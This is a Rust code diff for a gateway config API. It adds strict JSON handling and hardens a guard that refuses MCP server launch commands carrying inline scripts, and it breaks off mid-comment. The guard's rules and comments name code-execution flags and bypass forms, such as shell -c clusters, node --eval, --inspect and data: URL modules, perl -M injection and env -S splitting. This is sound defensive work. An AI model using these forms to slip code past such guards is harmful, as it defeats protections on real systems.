@@ -20,7 +20,7 @@ use axum::response::{
     IntoResponse, Response,
 };
 use axum::{
-    extract::{Path, State},
+    extract::{rejection::JsonRejection, FromRequest, Path, Request, State},
     http::{HeaderMap, StatusCode},
     response::Json,
     routing::{get, post, put},
@@ -31,11 +31,13 @@ use serde_json::json;
 #[cfg(feature = "whatsapp-web")]
 use std::convert::Infallible;
 
+use super::client_provider_id::client_provider_id;
 use super::AppState;
 use crate::config::api_url::{looks_like_api_key, validate_api_url};
 use crate::config::schema::{
     DiscordConfig, LarkConfig, McpServerConfig, SlackConfig, TelegramConfig,
 };
+use crate::providers::without_userinfo_and_query;
 use crate::security::AutonomyLevel;
 
 /// Build the `/api/v1/config*` router. Merged alongside `api_v1::router()` so
@@ -148,6 +150,66 @@ fn err_400(msg: impl Into<String>) -> ApiError {
     )
 }
 
+fn err_404(msg: impl Into<String>) -> ApiError {
+    (
+        StatusCode::NOT_FOUND,
+        Json(json!({ "error": "not_found", "detail": msg.into() })),
+    )
+}
+
+/// A write whose body names nothing to change. Answering it with success would
+/// tell a client that sent a misspelled or empty body that its write took effect.
+fn err_nothing_to_apply(what: &str) -> ApiError {
+    (
+        StatusCode::BAD_REQUEST,
+        Json(json!({
+            "error": "nothing_to_apply",
+            "detail": format!("the {what} request carries no field to change"),
+        })),
+    )
+}
+
+/// The JSON body extractor of every config write.
+///
+/// A body that does not parse, or names a field the route does not know, is
+/// answered in the config API's own error shape. Axum's default is a plain-text
+/// rejection with a different status for a data error (422), so a client would
+/// have to read two shapes from one API.
+///
+/// A body the extractor refuses is answered before the handler runs, and so
+/// before the handler's `check_auth`: an unauthenticated client that sends a
+/// malformed body sees this 400 where it would otherwise have seen the 401.
+pub(crate) struct StrictJson<T>(pub T);
+
+impl<T, S> FromRequest<S> for StrictJson<T>
+where
+    T: serde::de::DeserializeOwned,
+    S: Send + Sync,
+{
+    type Rejection = ApiError;
+
+    async fn from_request(req: Request, state: &S) -> Result<Self, Self::Rejection> {
+        match Json::<T>::from_request(req, state).await {
+            Ok(Json(value)) => Ok(Self(value)),
+            Err(rejection) => Err(json_rejection(&rejection)),
+        }
+    }
+}
+
+/// A rejected body in the config API's shape. The status stays 413 or 415 where
+/// the body was too large or not JSON, and a body that parsed as JSON but not
+/// as this route's type becomes the 400 every other refusal here uses.
+fn json_rejection(rejection: &JsonRejection) -> ApiError {
+    let status = match rejection.status() {
+        StatusCode::UNPROCESSABLE_ENTITY => StatusCode::BAD_REQUEST,
+        other => other,
+    };
+    (
+        status,
+        Json(json!({ "error": "bad_request", "detail": rejection.body_text() })),
+    )
+}
+
 // ── GET /config ──────────────────────────────────────────────────────────────
 
 /// Returns the running config as JSON, with provider/API secrets redacted —
@@ -182,7 +244,7 @@ async fn get_config(
 /// non-secret look-alikes: `secrets` (a config section), `max_tokens` and
 /// other counts ending in the plural `_tokens`, and
 /// `rate_limit_max_keys` / `idempotency_max_keys` (counts ending in `_keys`).
-pub(crate) fn redact_secrets_in_json(v: &mut serde_json::Value) {
+pub fn redact_secrets_in_json(v: &mut serde_json::Value) {
     fn is_secret_key(k: &str) -> bool {
         let k = k.to_ascii_lowercase();
         k.ends_with("_token")           // bot_token, access_token, verify_token, verification_token, …
@@ -230,7 +292,7 @@ pub(crate) fn redact_secrets_in_json(v: &mut serde_json::Value) {
 
 /// Clear every secret field before a Config is serialized into an API response.
 /// Keep in sync with the encrypt/decrypt lists in config::schema.
-pub(crate) fn redact_config_secrets(cfg: &mut crate::config::Config) {
+pub fn redact_config_secrets(cfg: &mut crate::config::Config) {
     cfg.api_key = None;
     // Per-provider keys are the same credential class as `api_key` and are
     // decrypted in memory — clear the whole map so none leak in the response.
@@ -391,6 +453,7 @@ fn sanitize_api_url(value: &str) -> Option<String> {
 // ── PUT /config/model ────────────────────────────────────────────────────────
 
 #[derive(Deserialize)]
+#[serde(deny_unknown_fields)]
 struct ModelBody {
     #[serde(default)]
     provider: Option<String>,
@@ -398,6 +461,19 @@ struct ModelBody {
     model: Option<String>,
     #[serde(default)]
     temperature: Option<f64>,
+}
+
+impl ModelBody {
+    /// Whether the body names no field to change. The fields are destructured
+    /// by name, so a field added later cannot be left out of this check.
+    fn is_empty(&self) -> bool {
+        let Self {
+            provider,
+            model,
+            temperature,
+        } = self;
+        provider.is_none() && model.is_none() && temperature.is_none()
+    }
 }
 
 /// Serializes config-file mutations made through the gateway config API behind a
@@ -543,13 +619,17 @@ fn provider_switch_warning(cfg: &crate::config::Config, provider_changed: bool) 
         return None;
     }
     let provider = cfg.default_provider.as_deref()?;
+    // The warning is answered to the console, so it names the provider in the
+    // form /status shows. Credential checks below still use the configured id;
+    // only the interpolated name is redacted.
+    let shown_provider = without_userinfo_and_query(provider);
     // A provider whose subscription login was removed is not waiting for a
     // key: the key belongs to a different provider, and the refusal names
     // it. "No API key found" would send the operator after a key that cannot
     // help.
     if let Some(sentence) = crate::providers::removed_login_refusal(provider) {
         return Some(format!(
-            "Channels and chat can't use '{provider}': {sentence}"
+            "Channels and chat can't use '{shown_provider}': {sentence}"
         ));
     }
     // Ask the same question the send path asks, with the same inputs: the
@@ -562,7 +642,7 @@ fn provider_switch_warning(cfg: &crate::config::Config, provider_changed: bool) 
         return None;
     }
     Some(format!(
-        "No API key found for '{provider}'. If it needs one, channels and chat \
+        "No API key found for '{shown_provider}'. If it needs one, channels and chat \
          can't use it until you add it in Configuration."
     ))
 }
@@ -570,16 +650,23 @@ fn provider_switch_warning(cfg: &crate::config::Config, provider_changed: bool) 
 async fn set_model(
     State(state): State<AppState>,
     headers: HeaderMap,
-    Json(body): Json<ModelBody>,
+    StrictJson(body): StrictJson<ModelBody>,
 ) -> Result<Json<serde_json::Value>, ApiError> {
     check_auth(&state, &headers)?;
+    if body.is_empty() {
+        return Err(err_nothing_to_apply("model"));
+    }
     let provider_changed = body.provider.is_some();
     let (_guard, mut cfg) = lock_and_load(&state).await?;
     if let Some(p) = body.provider {
         let new_provider = if p.trim().is_empty() {
             None
         } else {
-            Some(p.trim().to_string())
+            // A client may send the redacted form `/status` shows. Store the
+            // configured id, so the switch does not save a form that cannot be
+            // called. The ids are the ones this write would save.
+            let id = client_provider_id(&cfg, p.trim()).map_err(err_400)?;
+            Some(id)
         };
         switch_active_provider(&mut cfg, new_provider);
     }
@@ -595,7 +682,7 @@ async fn set_model(
     }
     let warning = provider_switch_warning(&cfg, provider_changed);
     let mut resp = json!({
-        "default_provider": cfg.default_provider,
+        "default_provider": cfg.default_provider.as_deref().map(without_userinfo_and_query),
         "default_model": cfg.default_model,
         "default_temperature": cfg.default_temperature,
     });
@@ -609,6 +696,7 @@ async fn set_model(
 // ── PUT /config/autonomy ─────────────────────────────────────────────────────
 
 #[derive(Deserialize)]
+#[serde(deny_unknown_fields)]
 pub(crate) struct AutonomyBody {
     #[serde(default)]
     level: Option<String>,
@@ -634,8 +722,8 @@ pub(crate) struct AutonomyBody {
     ///
     /// The key it wrote (`autonomy.max_cost_per_day_cents`) is gone: it was a
     /// money ceiling that was never enforced, replaced by `[cost]
-    /// max_tokens_per_day`, which is. A console built against the old shape
-    /// still sends this field, and rejecting the whole request over it would
+    /// max_tokens_per_day`, which is. An older client built against the old
+    /// shape may still send this field, and rejecting the whole request over it would
     /// break every other autonomy edit in the same PATCH. Remove after the
     /// console has shipped its side.
     #[serde(default)]
@@ -646,6 +734,38 @@ pub(crate) struct AutonomyBody {
     block_high_risk_commands: Option<bool>,
     #[serde(default)]
     require_approval_for_medium_risk: Option<bool>,
+}
+
+impl AutonomyBody {
+    /// Whether the body names no field that changes the policy. The retired
+    /// `max_cost_per_day_cents` is parsed but changes nothing, so it does not
+    /// count. The fields are destructured by name, so a field added later
+    /// cannot be left out of this check.
+    fn is_empty(&self) -> bool {
+        let Self {
+            level,
+            preset,
+            auto_approve,
+            always_ask,
+            allowed_commands,
+            forbidden_paths,
+            max_actions_per_hour,
+            max_cost_per_day_cents: _,
+            workspace_only,
+            block_high_risk_commands,
+            require_approval_for_medium_risk,
+        } = self;
+        level.is_none()
+            && preset.is_none()
+            && auto_approve.is_none()
+            && always_ask.is_none()
+            && allowed_commands.is_none()
+            && forbidden_paths.is_none()
+            && max_actions_per_hour.is_none()
+            && workspace_only.is_none()
+            && block_high_risk_commands.is_none()
+            && require_approval_for_medium_risk.is_none()
+    }
 }
 
 /// Accept both `read_only` (UI spelling) and `readonly` (enum serde spelling).
@@ -670,9 +790,12 @@ fn sets_readonly_or_full(level: Option<AutonomyLevel>) -> bool {
 pub(crate) async fn set_autonomy(
     State(state): State<AppState>,
     headers: HeaderMap,
-    Json(body): Json<AutonomyBody>,
+    StrictJson(body): StrictJson<AutonomyBody>,
 ) -> Result<Json<serde_json::Value>, ApiError> {
     check_auth(&state, &headers)?;
+    if body.is_empty() {
+        return Err(err_nothing_to_apply("autonomy"));
+    }
     let (_guard, mut cfg) = lock_and_load(&state).await?;
     // The explicit level, parsed before anything is written so an invalid one
     // is rejected rather than half-applied.
@@ -791,6 +914,7 @@ const MAX_MCP_SERVERS_API: usize = 10;
 /// (matching the `/secrets` and `/config/knowledge` write contract) — re-adding a
 /// server to fix a typo must not wipe its stored env/args.
 #[derive(Deserialize)]
+#[serde(deny_unknown_fields)]
 struct McpServerBody {
     command: String,
     #[serde(default)]
@@ -834,13 +958,27 @@ fn validate_mcp_command(command: &str) -> Result<(), ApiError> {
 /// A program that cannot be resolved at all is refused: an entry whose
 /// program is unknown cannot be shown to be free of an inline script.
 fn validate_mcp_launch(command: &str, args: &[String]) -> Result<(), ApiError> {
-    check_launch_chain(&program_basename(command), args, 0)
+    let mut budget = MAX_CHAIN_PROGRAMS;
+    check_launch_chain(&program_basename(command), args, 0, &mut budget)
 }
 
 /// How deep the program chain may go: an `env` that runs another `env`, or
 /// a package runner that runs another program. The bound keeps a command
 /// that nests them forever from looping.
 const MAX_PROGRAM_NESTING: usize = 8;
+
+/// How many programs one entry may put in its chain. A package runner treats
+/// every positional argument as a candidate program, so without a bound a
+/// list of `npx` words would multiply the programs to check; a real entry
+/// has a handful. The runner and its candidates count, so a runner with 256
+/// positional arguments is over the limit.
+const MAX_CHAIN_PROGRAMS: usize = 256;
+
+/// How many arguments one program of the chain may be given. The request
+/// body may be tens of kilobytes of empty strings, and the guard reads every
+/// argument of every program it checks; this bounds that work by a constant,
+/// whatever the structure of the chain. A real entry has a few arguments.
+const MAX_LAUNCH_ARGS: usize = 256;
 
 /// How many times an `env -S` string may split the argument list again.
 const MAX_ENV_SPLITS: usize = 8;
@@ -850,26 +988,104 @@ const MAX_ENV_SPLITS: usize = 8;
 ///
 /// The chain is the program itself and, behind it, the programs it runs:
 /// `env` runs the program behind it, and a package runner (`npx`,
-/// `npm exec`) runs the program it is asked to run. Every program in the
+/// `npm exec`, `npm x`) runs the program it is asked to run — the program
+/// behind its `--`, or one of its positional arguments. Every program in the
 /// chain is checked, so `npx --call '…'` is refused by the runner's rule
 /// and `npx -- node -e '…'` by the interpreter's.
 ///
 /// A program that cannot be resolved at all is refused: an entry whose
 /// program is unknown cannot be shown to be free of an inline script.
-fn check_launch_chain(program: &str, args: &[String], depth: usize) -> Result<(), ApiError> {
-    if depth >= MAX_PROGRAM_NESTING {
-        return Err(unresolved_program(program));
+fn check_launch_chain(
+    program: &str,
+    args: &[String],
+    depth: usize,
+    budget: &mut usize,
+) -> Result<(), ApiError> {
+    // The three limits (nesting depth, program budget, argument cap) are checked
+    // before anything is read or copied.
+    if depth >= MAX_PROGRAM_NESTING || *budget == 0 || args.len() > MAX_LAUNCH_ARGS {
+        return Err(chain_too_complex(program));
     }
+    *budget -= 1;
     if let Some(flag) = inline_script_flag(program, args) {
         return Err(err_400(format!(
             "MCP command '{program}' may not be given an inline script ({flag}); \
              the config API runs a program, not a script"
         )));
     }
-    for (child, child_args) in child_programs(program, args)? {
-        check_launch_chain(&child, &child_args, depth + 1)?;
+    if is_package_runner(program, args) {
+        // The runner's options and their values cannot be told apart from
+        // the package without a list of every option npm takes a value for,
+        // and npm has shorthands (`-C`, `--reg`) and options a list forgets.
+        // So every positional argument before the `--` is a candidate
+        // program, with the arguments after it. A value such as `/tmp` is
+        // only a candidate named `tmp`, which no rule reads. A candidate
+        // named like an interpreter and followed by an inline flag is
+        // refused even when it is the package's own argument: that is an
+        // over-refusal the guard accepts.
+        //
+        // Each candidate is a slice of the arguments and is descended into
+        // before the next one is looked at. A candidate costs one allocation
+        // for its program name. A candidate named `env` copies the arguments
+        // behind it to read them: `env_command_list` copies them once, plus
+        // one copy per `-S` split, up to `MAX_ENV_SPLITS`. A candidate that is
+        // not skipped is copied again by `env_child`. A skipped candidate does
+        // not use the program budget. The cost stays bounded by
+        // `MAX_LAUNCH_ARGS` and `MAX_ENV_SPLITS`, since the runner's own
+        // arguments are capped at `MAX_LAUNCH_ARGS` on entry.
+        let end = package_runner_separator(program, args).unwrap_or(args.len());
+        // npm's arguments open with its own subcommand, so the candidates
+        // are looked for behind it; `npx` has no subcommand of its own.
+        let start = match program {
+            "npm" => npm_runner_subcommand(args).map_or(end, |subcommand| subcommand + 1),
+            _ => 0,
+        };
+        for index in start..end {
+            if args[index].starts_with('-') {
+                continue;
+            }
+            let candidate = package_program(&args[index]);
+            // A candidate is usually a package, and npm installs a package
+            // called `env` rather than run GNU `env`. But npx runs a binary
+            // it finds in the global bin directory, so a candidate named
+            // `env` can be GNU `env`. A path that ends in `env` (a virtual
+            // environment, `--prefix /srv/app/env`) is not GNU `env` by its
+            // name. It is skipped in two cases. Either the arguments behind it
+            // are read in full and name no program, or they cannot be read and
+            // no later word is a `-S` or `NAME=value` form. In
+            // `npx --prefix /srv/app/env -y pkg`, GNU `env` would stop at `-y`,
+            // an option it does not know, so the guard cannot read the words
+            // behind it. Every plain word is checked as a
+            // candidate of its own, `pkg` included. The entry is accepted
+            // because no `-S` or `NAME=value` word follows. Any other `env`
+            // candidate is read as `env`.
+            if candidate == "env" && env_known_to_run_nothing(&args[index + 1..end]) {
+                continue;
+            }
+            check_launch_chain(&candidate, &args[index + 1..end], depth + 1, budget)?;
+        }
+        // The program behind the `--` is the one the runner was asked to
+        // run, with the arguments that follow it.
+        if let Some(command) = args.get(end + 1) {
+            let command = program_basename(command);
+            check_launch_chain(&command, &args[end + 2..], depth + 1, budget)?;
+        }
+        return Ok(());
+    }
+    for (child, child_args) in env_child(program, args)? {
+        check_launch_chain(&child, &child_args, depth + 1, budget)?;
     }
     Ok(())
+}
+
+/// The refusal for an entry whose chain of programs is longer or more
+/// complex than the guard follows: it cannot be shown to be free of an
+/// inline script.
+fn chain_too_complex(program: &str) -> ApiError {
+    err_400(format!(
+        "MCP command '{program}' may not be given an inline script: the launch chain \
+         is too long or too complex to verify; the config API runs a program, not a script"
+    ))
 }
 
 /// The refusal for a command whose program cannot be resolved.
@@ -880,38 +1096,81 @@ fn unresolved_program(program: &str) -> ApiError {
     ))
 }
 
-/// The programs `program` runs in turn, and the arguments each of them
-/// would see.
+/// The program `env` runs, and the arguments it would see: empty for any
+/// other program.
 ///
 /// `env` runs the first argument that is neither an option nor a
 /// `VAR=value` assignment; an `env -S` string is split into words the way
 /// GNU `env` splits it, and a nested `env` is resolved in turn. A package
-/// runner (`npx`, `npm exec`) runs the program it is asked to run.
-fn child_programs(program: &str, args: &[String]) -> Result<Vec<(String, Vec<String>)>, ApiError> {
-    if program == "env" {
-        let Some(command_list) = env_command_list(args) else {
-            return Err(unresolved_program(program));
-        };
-        let Some((child, child_args)) = env_program_and_args(&command_list) else {
-            return Err(unresolved_program(program));
-        };
-        return Ok(vec![(child, child_args)]);
+/// runner is not read here: it runs the program behind its `--`, or one of
+/// its positional arguments, and [`check_launch_chain`] walks those.
+fn env_child(program: &str, args: &[String]) -> Result<Vec<(String, Vec<String>)>, ApiError> {
+    if program != "env" {
+        return Ok(Vec::new());
     }
-    if is_package_runner(program, args) {
-        // Everything after the `--` is the program the runner was asked to
-        // run, and the arguments that follow it.
-        let Some(separator) = package_runner_separator(program, args) else {
-            return Ok(Vec::new());
-        };
-        let Some(child) = args.get(separator + 1) else {
-            return Ok(Vec::new());
-        };
-        return Ok(vec![(
-            program_basename(child),
-            args[separator + 2..].to_vec(),
-        )]);
+    let Some(command_list) = env_command_list(args) else {
+        return Err(unresolved_program(program));
+    };
+    let Some((child, child_args)) = env_program_and_args(&command_list) else {
+        return Err(unresolved_program(program));
+    };
+    // The `NAME=value` words set variables for the program behind them, so
+    // they are read like the entry's own `env`.
+    for (name, value) in env_assignments(&command_list) {
+        if let Some(flag) = env_inline_script_flag(name, value) {
+            return Err(env_inline_script_error(name, &flag));
+        }
     }
-    Ok(Vec::new())
+    Ok(vec![(child, child_args)])
+}
+
+/// Whether an `env` given `args` runs no program, as far as the guard can read the arguments.
+///
+/// True when the arguments are read in full and name no program: none at
+/// all, or only assignments. When they cannot be read (an option the guard
+/// does not know, a `-S` string it cannot split, more nested `-S` than it
+/// follows), `env` may still run a program, so the answer is true only if no
+/// `-S` word and no `NAME=value` word follows. A plain word is not checked
+/// here: the candidate loop checks every plain word as a candidate of its own.
+/// A `-S` word assembles a program from words that are not candidates, and an
+/// assignment changes the environment of the next program, so either one could
+/// hand `env` a program the loop never sees.
+fn env_known_to_run_nothing(args: &[String]) -> bool {
+    match env_command_list(args) {
+        Some(command) => env_program_and_args(&command).is_none(),
+        None => !args
+            .iter()
+            .any(|arg| env_split_string_word(arg) || env_assignment_word(arg)),
+    }
+}
+
+/// Whether an argument may be `env`'s `-S`/`--split-string` option: `--split-string`
+/// or any prefix of it, with or without a value, or a short cluster that
+/// holds an `S` (`-S`, `-Sx`, `-iS`). A cluster that only looks like one is
+/// read as one: the answer is used to refuse.
+fn env_split_string_word(arg: &str) -> bool {
+    match arg.strip_prefix("--") {
+        Some(body) => {
+            let name = body.split('=').next().unwrap_or_default();
+            !name.is_empty() && "split-string".starts_with(name)
+        }
+        None => arg.starts_with('-') && arg.contains('S'),
+    }
+}
+
+/// Whether an argument is a `NAME=value` word that `env` would set for the
+/// program behind it. An option with an attached value (`--root=/srv`) is not.
+fn env_assignment_word(arg: &str) -> bool {
+    !arg.starts_with('-') && is_env_assignment(arg)
+}
+
+/// The program a package spec runs: its last path segment without the
+/// version suffix, folded to lower case — `node@22` runs `node`, and
+/// `@scope/pkg` runs `pkg`.
+fn package_program(spec: &str) -> String {
+    let segment = spec.rsplit('/').next().unwrap_or(spec);
+    let program = segment.split('@').next().unwrap_or(segment);
+    program.to_ascii_lowercase()
 }
 
 /// The argument list `env` would really run: the assignments it sets, the
@@ -1189,14 +1448,28 @@ fn env_program_and_args(command: &[String]) -> Option<(String, Vec<String>)> {
     Some((program_basename(&rest[index]), rest[index + 1..].to_vec()))
 }
 
+/// The `NAME=value` words that `env` sets before it runs the program: the
+/// words in front of the program in an `env` command list.
+fn env_assignments(command: &[String]) -> impl Iterator<Item = (&str, &str)> {
+    let rest = match command.first() {
+        Some(first) if first == "-" => &command[1..],
+        _ => command,
+    };
+    rest.iter()
+        .take_while(|arg| is_env_assignment(arg))
+        .filter_map(|arg| arg.split_once('='))
+}
+
 /// The name of the program a command names: the part after the last path
-/// separator, so `/bin/bash` and `bash` are the same program.
+/// separator, so `/bin/bash` and `bash` are the same program, folded to
+/// lower case so `/bin/SH` is `sh` too — a file system may be
+/// case-insensitive.
 fn program_basename(command: &str) -> String {
     command
         .rsplit(['/', '\\'])
         .next()
         .unwrap_or(command)
-        .to_string()
+        .to_ascii_lowercase()
 }
 
 /// An `env` argument that sets a variable (`NAME=value`) rather than naming
@@ -1321,38 +1594,232 @@ fn is_gnu_space(c: char) -> bool {
 /// The flag that makes `program` read a script out of its arguments, if any.
 ///
 /// A shell reads the next argument as a command with `-c`; the interpreters
-/// that take code inline each have their own flag. A program that only starts
-/// other programs — `uvx`, `docker` — has none of its own; the exception is
-/// `npx`/`npm exec`, whose `-c`/`--call` runs a shell command and is refused.
+/// that take code inline each have their own flag. A short option is read
+/// as a cluster: the flag is found when any letter of the argument carries
+/// it, alone, combined (`-lc`) or with the value attached (`-c'code'`).
+/// A program that only starts other programs — `uvx`, `docker` — has none
+/// of its own; the exception is `npx`/`npm exec` (or `npm x`), whose
+/// `-c`/`--call` runs a shell command and is refused.
+///
+/// `program` is the folded name `program_basename` resolved, so the match
+/// is on lower case: `/bin/SH` and `Python3` name the same programs as
+/// `sh` and `python3`.
 fn inline_script_flag(program: &str, args: &[String]) -> Option<String> {
     match program {
-        "sh" | "bash" | "zsh" | "dash" | "ksh" | "fish" => {
-            args.iter().find(|arg| shell_reads_a_command(arg)).cloned()
-        }
-        "node" => args.iter().find_map(|arg| match arg.as_str() {
-            "-e" | "--eval" | "-p" | "--print" => Some(arg.clone()),
-            other if other.starts_with("--eval=") => Some("--eval".to_string()),
-            other if other.starts_with("--print=") => Some("--print".to_string()),
-            _ => None,
-        }),
-        // `perl -E` is `perl -e` with `use feature` enabled.
-        "perl" => args
+        "sh" | "bash" | "zsh" | "dash" | "ksh" => args
             .iter()
-            .find(|arg| matches!(arg.as_str(), "-e" | "-E"))
+            .find(|arg| short_option_carries_letter(arg, &['c'], &[]))
             .cloned(),
-        "ruby" => args.iter().find(|arg| arg.as_str() == "-e").cloned(),
+        "fish" => args.iter().find_map(|arg| fish_inline_flag(arg)),
+        "node" => {
+            (0..args.len()).find_map(|index| node_inline_flag(&args[index], args.get(index + 1)))
+        }
+        "perl" => args.iter().find(|arg| perl_inline_flag(arg)).cloned(),
+        "ruby" => args
+            .iter()
+            .find(|arg| short_option_carries_letter(arg, &['e'], RUBY_VALUE_LETTERS))
+            .cloned(),
         "deno" => args.iter().find(|arg| arg.as_str() == "eval").cloned(),
-        // `npx` and `npm exec` run a command rather than a package when
-        // they are given `-c`/`--call`. The program they are asked to run
-        // is resolved before the flag is looked for, so `npx -- node -e …`
-        // is refused by the `node` rule.
+        // `npx` and `npm exec` (or `npm x`) run a command rather than a
+        // package when they are given `-c`/`--call`. The program they are
+        // asked to run is resolved before the flag is looked for, so
+        // `npx -- node -e …` is refused by the `node` rule.
         "npx" => package_runner_call_flag(program, args),
         // `npm exec` is `npx` under another name: it runs a command rather
         // than a package when it is given `-c`/`--call`.
         "npm" if is_package_runner(program, args) => package_runner_call_flag(program, args),
-        _ if is_python_program(program) => args.iter().find(|arg| arg.as_str() == "-c").cloned(),
+        _ if is_python_program(program) => args
+            .iter()
+            .find(|arg| short_option_carries_letter(arg, &['c'], PYTHON_VALUE_LETTERS))
+            .cloned(),
         _ => None,
     }
+}
+
+/// The short options of each interpreter that take a value, and with it the
+/// rest of their argument: `-Wignore::DeprecationWarning` is the option `-W`
+/// with a value, not a cluster of flags. Read from `python3 --help`,
+/// `node --help`, `perl -h` and ruby's usage text (`-I directory`,
+/// `-r library`). An option that only takes digits and goes on reading the
+/// cluster (perl's `-l` and `-0`) is not listed.
+const PYTHON_VALUE_LETTERS: &[char] = &['m', 'W', 'X'];
+const NODE_VALUE_LETTERS: &[char] = &['r', 'C'];
+const PERL_VALUE_LETTERS: &[char] = &['I', 'M', 'm'];
+const RUBY_VALUE_LETTERS: &[char] = &['r', 'I'];
+
+/// How a short-option argument reads.
+enum ClusterScan<'a> {
+    /// A letter of the cluster is one of the flags looked for.
+    Flag,
+    /// A letter that takes a value comes first: the rest of the argument is
+    /// its value, not more flags.
+    Value { letter: char, value: &'a str },
+    /// Neither.
+    Plain,
+}
+
+/// Read a short-option argument as a cluster, left to right.
+///
+/// A single leading `-` starts one or more short flags, so the letter `c`
+/// in `-c`, in a combined flag (`-lc`, `-Sc`) and in an attached value
+/// (`-c'code'`) is the same flag. The reading stops at the first letter that
+/// takes a value (`value_letters`): what follows it is that value, so the
+/// `e` of `-rbundler/setup` is not the flag `-e`. A long option (`--norc`)
+/// and a bare `-` are not short options.
+fn scan_short_option<'a>(arg: &'a str, flags: &[char], value_letters: &[char]) -> ClusterScan<'a> {
+    let Some(cluster) = arg.strip_prefix('-') else {
+        return ClusterScan::Plain;
+    };
+    // A long option (`--norc`) and a bare `-` are not command flags.
+    if cluster.is_empty() || cluster.starts_with('-') {
+        return ClusterScan::Plain;
+    }
+    for (index, letter) in cluster.char_indices() {
+        if flags.contains(&letter) {
+            return ClusterScan::Flag;
+        }
+        if value_letters.contains(&letter) {
+            let value = &cluster[index + letter.len_utf8()..];
+            return ClusterScan::Value { letter, value };
+        }
+    }
+    ClusterScan::Plain
+}
+
+/// Whether a short-option argument is a cluster that carries one of
+/// `letters` before any letter that takes a value, its own value attached or
+/// not.
+fn short_option_carries_letter(arg: &str, letters: &[char], value_letters: &[char]) -> bool {
+    matches!(
+        scan_short_option(arg, letters, value_letters),
+        ClusterScan::Flag
+    )
+}
+
+/// Whether a perl argument runs code: `-e`/`-E`, or a `-M`/`-m` whose
+/// argument is more than a module name.
+///
+/// `perl -E` is `perl -e` with `use feature` enabled. Perl builds
+/// `use <argument> ;` out of `-M<argument>`, so `-Mstrict;print(1)` runs the
+/// `print`. Only the module name is spliced into the statement: what follows
+/// an `=` is an import list passed as a string.
+fn perl_inline_flag(arg: &str) -> bool {
+    match scan_short_option(arg, &['e', 'E'], PERL_VALUE_LETTERS) {
+        ClusterScan::Flag => true,
+        ClusterScan::Value {
+            letter: 'M' | 'm',
+            value,
+        } => {
+            let module = value.split_once('=').map_or(value, |(module, _)| module);
+            let module = module.strip_prefix('-').unwrap_or(module);
+            module.is_empty()
+                || !module
+                    .chars()
+                    .all(|c| c.is_ascii_alphanumeric() || c == '_' || c == ':')
+        }
+        _ => false,
+    }
+}
+
+/// The flag that makes fish read a command from its arguments, if `arg` is
+/// it: `-c`/`--command` or `-C`/`--execute`, in a cluster (`-iC`) or with
+/// the command attached (`--command='cmd'`).
+fn fish_inline_flag(arg: &str) -> Option<String> {
+    if short_option_carries_letter(arg, &['c', 'C'], &[]) {
+        return Some(arg.to_string());
+    }
+    let long = arg.strip_prefix("--")?;
+    match long.split('=').next()? {
+        "command" => Some("--command".to_string()),
+        "execute" => Some("--execute".to_string()),
+        _ => None,
+    }
+}
+
+/// The node flag that runs code from the arguments, if `arg` is it.
+///
+/// `-e`/`-p` read code inline, alone (`-e code`), in a cluster (`-pe`) or
+/// with the code attached (`-p1+1`); `--eval`/`--print` are their long
+/// forms, with the value attached (`--eval=code`) or not. `--import`,
+/// `--require`, `-r` and the loader flags hand node a module to run; a
+/// module given as a `data:` URL is code with no file behind it. The
+/// debugger flags open a port that takes code (see [`node_debugger_flag`]).
+fn node_inline_flag(arg: &str, next: Option<&String>) -> Option<String> {
+    if short_option_carries_letter(arg, &['e', 'p'], NODE_VALUE_LETTERS) {
+        return Some(arg.to_string());
+    }
+    match arg {
+        "--eval" | "--print" => Some(arg.to_string()),
+        other if other.starts_with("--eval=") => Some("--eval".to_string()),
+        other if other.starts_with("--print=") => Some("--print".to_string()),
+        _ => node_debugger_flag(arg).or_else(|| node_module_flag(arg, next)),
+    }
+}
+
+/// The description of the node flag that opens a debugger port, if `arg` is
+/// `--inspect`, `--inspect-brk` or `--inspect-wait`, with or without
+/// `=host:port`: the flag's name and the reason it is refused, for the
+/// message that names it.
+///
+/// The inspector takes commands over a socket: with a host such as
+/// `0.0.0.0` it hands code execution to whoever can reach the port. Node
+/// reads `_` in the name as `-`. The flags that only set the port a
+/// debugger would use (`--inspect-port`) open nothing and are left alone.
+fn node_debugger_flag(arg: &str) -> Option<String> {
+    let name = arg.split('=').next()?.replace('_', "-");
+    matches!(
+        name.as_str(),
+        "--inspect" | "--inspect-brk" | "--inspect-wait"
+    )
+    .then(|| format!("{name}, which opens a debugger port"))
+}
+
+/// The node flag that loads a module, if `arg` is `--import`, `--require`,
+/// `-r`, `--loader` or `--experimental-loader` and the module is a `data:`
+/// URL: attached (`--import=data:…`, `-rdata:…`) or in the next argument.
+/// A module behind a package name or a file is left alone: this is a guard
+/// on inline code, not a sandbox.
+fn node_module_flag(arg: &str, next: Option<&String>) -> Option<String> {
+    // `-r`, with its module attached (`-rdata:…`) or in the next argument.
+    if let Some(attached) = arg.strip_prefix("-r") {
+        let module = if attached.is_empty() {
+            next.map(String::as_str)?
+        } else {
+            attached
+        };
+        return is_data_url(module).then(|| "-r".to_string());
+    }
+    // A long flag, with its module after an `=` or in the next argument.
+    // Node reads `_` in the name as `-`.
+    let (name, attached) = match arg.split_once('=') {
+        Some((name, module)) => (name, Some(module)),
+        None => (arg, None),
+    };
+    let name = name.replace('_', "-");
+    if !matches!(
+        name.as_str(),
+        "--import" | "--require" | "--loader" | "--experimental-loader"
+    ) {
+        return None;
+    }
+    let module = match attached {
+        Some(module) => module,
+        None => next.map(String::as_str)?,
+    };
+    is_data_url(module).then_some(name)
+}
+
+/// Whether a module specifier is a `data:` URL. Node reads the scheme
+/// case-insensitively and, like any URL parser, skips leading control
+/// characters and spaces and drops a tab or a newline inside the value.
+fn is_data_url(module: &str) -> bool {
+    let module: String = module
+        .trim_start_matches(|c: char| c <= ' ')
+        .chars()
+        .filter(|c| !matches!(c, '\t' | '\n' | '\r'))
+        .take(5)
+        .collect();
+    module.eq_ignore_ascii_case("data:")
 }
 
 /// The `npx`/`npm exec` flag that runs a command instead of a package.
@@ -1373,25 +1840,47 @@ fn package_runner_call_flag(program: &str, args: &[String]) -> Option<String> {
 fn is_package_runner(program: &str, args: &[String]) -> bool {
     match program {
         "npx" => true,
-        "npm" => args.iter().any(|arg| arg.as_str() == "exec"),
+        "npm" => npm_runner_subcommand(args).is_some(),
         _ => false,
     }
+}
+
+/// The short options of `npx` and `npm` that take a value and are read in a
+/// cluster. `-w` is `--workspace`. `-p` is not here: in nopt it is
+/// `--parseable`, a flag with no value, so the `c` of `-pc` is `-c`; only
+/// an exact `-p` is npx's `--package`, and the argument after it is just
